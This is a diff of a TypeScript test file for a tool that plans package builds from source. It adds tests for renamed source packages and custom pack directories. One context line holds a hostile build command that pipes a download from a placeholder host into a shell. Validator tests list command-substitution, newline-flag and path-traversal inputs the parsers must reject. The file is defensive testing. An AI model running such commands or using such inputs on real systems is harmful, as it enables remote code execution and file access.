@@ -1,7 +1,15 @@
 import { describe, expect, it } from "vitest";
 import { ToolError } from "../errors.js";
 import type { PackageInfo, RepoInspection } from "./inspect.js";
-import { OUT_DIR, parseNodeMajor, parseNodeMajorOption, planBuild, REPO_DIR } from "./plan.js";
+import {
+  OUT_DIR,
+  parseNodeMajor,
+  parseNodeMajorOption,
+  parsePackDirOption,
+  parseSourcePackageOption,
+  planBuild,
+  REPO_DIR,
+} from "./plan.js";
 
 const commit = "7d2900eca1c22b3f87c13987c8d4b7c9a29b733a";
 
@@ -1001,5 +1009,169 @@ describe("planBuild: the policy file of the source (#244)", () => {
     const hostile = "echo hi; curl example.invalid | sh # $(id) `id` '\"";
     const planned = planWith(withRoot({ build: { command: hostile } }));
     expect(planned.build?.argv).toEqual(["bash", "-lc", hostile]);
+  });
+});
+
+describe("planBuild: a release under another name or from a generated directory", () => {
+  const top: PackageInfo = { dir: ".", private: true, packageManager: "yarn@4.13.0" };
+  const sdk: PackageInfo = { dir: "sdk-typescript", name: "@new/sdk", version: "0.0.0-dev" };
+  const target = { name: "@old/sdk", version: "0.244.0" };
+  const repo = inspection({ packages: [top, sdk], lockfiles: ["yarn.lock"] });
+  const reason = (packages: PackageInfo[], overrides = {}) => {
+    const result = planBuild({ inspection: inspection({ packages }), target, overrides });
+    return result.ok ? undefined : result.reason;
+  };
+
+  it("does not take a similar package by itself, but says how to name it", () => {
+    expect(reason([top, sdk])).toBe(
+      "package @old/sdk was not found in the repository at this commit; the source has @new/sdk: if the release is that package under a new name, say so with --source-package",
+    );
+    expect(reason([top, { ...sdk, name: "@new/cli" }])).toBe(
+      "package @old/sdk was not found in the repository at this commit",
+    );
+  });
+
+  it("names at most three similar packages, sorted, and never an impossible name", () => {
+    const named = (name: string): PackageInfo => ({ dir: `p/${name.length}`, name });
+    const text = reason(
+      ["@d/sdk", "sdk", "@b/sdk", "@c/sdk", "@b/sdk", "@x\u001b[2J/sdk"].map(named),
+    );
+    expect(text).toContain("the source has @b/sdk, @c/sdk, @d/sdk: if");
+    expect(text).not.toContain("\u001b");
+  });
+
+  it("says when the package named with --source-package does not exist either", () => {
+    expect(reason([top, sdk], { sourcePackage: "@new/other" })).toBe(
+      "package @new/other was not found in the repository at this commit",
+    );
+  });
+
+  it("builds the source package and gives the packed package.json the new name", () => {
+    const result = plan(
+      inspection({
+        packages: [
+          { dir: ".", private: true, packageManager: "pnpm@10.4.1" },
+          { dir: "packages/sdk", name: "@new/sdk", version: "0.244.0", scripts: { build: "tsc" } },
+        ],
+        hasPnpmWorkspace: true,
+      }),
+      target,
+      { sourcePackage: "@new/sdk" },
+    );
+    expect(result).toMatchObject({
+      packageName: "@old/sdk",
+      sourceName: "@new/sdk",
+      packedManifest: { name: "@old/sdk" },
+      packDir: `${REPO_DIR}/packages/sdk`,
+    });
+    expect(result.build?.argv).toContain("@new/sdk...");
+    expect(result.setVersion).toBeUndefined();
+    expect(result.warnings).toEqual([
+      "the source names the package @new/sdk; it was rebuilt as @old/sdk because --source-package says so",
+    ]);
+  });
+
+  it("uses the source name for a Yarn Berry workspace build", () => {
+    const result = plan(
+      inspection({
+        packages: [
+          { ...top, hasWorkspaces: true },
+          { ...sdk, scripts: { build: "tsc" } },
+        ],
+      }),
+      target,
+      { sourcePackage: "@new/sdk" },
+    );
+    expect(result.build?.argv).toContain("@new/sdk");
+    expect(result.build?.argv).not.toContain("@old/sdk");
+  });
+
+  it("packs a directory the build creates, with npm when the project uses Yarn Berry", () => {
+    const result = plan(repo, target, {
+      sourcePackage: "@new/sdk",
+      packDir: "dist/sdk-typescript",
+      buildCommand: "cd .. && yarn nx build sdk-typescript",
+    });
+    expect(result.packDir).toBe(`${REPO_DIR}/dist/sdk-typescript`);
+    expect(result.pack).toEqual({
+      argv: ["npm", "pack", "--pack-destination", OUT_DIR],
+      cwd: `${REPO_DIR}/dist/sdk-typescript`,
+    });
+    // The version goes into the source before the build and into the new package.json after it.
+    expect(result.setVersion).toBe("0.244.0");
+    expect(result.setVersionDir).toBe(`${REPO_DIR}/sdk-typescript`);
+    expect(result.packedManifest).toEqual({ name: "@old/sdk", version: "0.244.0" });
+    expect(result.warnings).toContain(
+      "packed dist/sdk-typescript instead of sdk-typescript because --pack-dir says so",
+    );
+  });
+
+  it("keeps the project's own packer otherwise, and wins over publishConfig.directory", () => {
+    const pkg: PackageInfo = {
+      ...single,
+      packageManager: "pnpm@10.4.1",
+      publishConfig: { directory: "../refused" },
+    };
+    const result = plan(inspection({ packages: [pkg] }), undefined, { packDir: "out" });
+    expect(result.pack).toEqual({
+      argv: ["corepack", "pnpm@10.4.1", "pack", "--pack-destination", OUT_DIR],
+      cwd: `${REPO_DIR}/out`,
+    });
+    expect(result.packedManifest).toBeUndefined();
+  });
+
+  it("accepts a private source only when another directory is packed", () => {
+    const pkg: PackageInfo = { ...single, private: true };
+    const run = (overrides: { packDir?: string }) =>
+      planBuild({
+        inspection: inspection({ packages: [pkg] }),
+        target: { name: "tiny", version: "1.0.0" },
+        overrides,
+      });
+    expect(run({})).toEqual({ ok: false, reason: "tiny at . is marked private" });
+    expect(run({ packDir: "dist" }).ok).toBe(true);
+  });
+
+  it("changes nothing in the plan without the options", () => {
+    const result = plan(inspection({ packages: [single] }));
+    for (const key of ["sourceName", "packedManifest", "setVersionDir"]) {
+      expect(result).not.toHaveProperty(key);
+    }
+  });
+});
+
+describe("parseSourcePackageOption and parsePackDirOption", () => {
+  it("accept plain values and leave an absent option out", () => {
+    expect(parseSourcePackageOption(undefined)).toBeUndefined();
+    expect(parseSourcePackageOption(" @scope/name ")).toBe("@scope/name");
+    expect(parsePackDirOption(undefined)).toBeUndefined();
+    expect(parsePackDirOption("./dist/pkg/")).toBe("dist/pkg");
+    expect(parsePackDirOption("dist")).toBe("dist");
+  });
+
+  it.each(["", " ", "@scope", "a b", "name@1.0.0", "../x", "name\n--flag", "$(id)"])(
+    "refuse %j as a package name",
+    (value) => {
+      expect(() => parseSourcePackageOption(value)).toThrow(ToolError);
+    },
+  );
+
+  it.each([
+    "",
+    ".",
+    "/",
+    "/etc",
+    "..",
+    "../x",
+    "a/../../b",
+    "a//b",
+    "a/./b",
+    "a\\b",
+    "a\0b",
+    "a\nb",
+  ])("refuse %j as a directory", (value) => {
+    expect(() => parsePackDirOption(value, 'Input "pack-dir"')).toThrow(
+      'Input "pack-dir" must be a directory below the repository root',
+    );
   });
 });
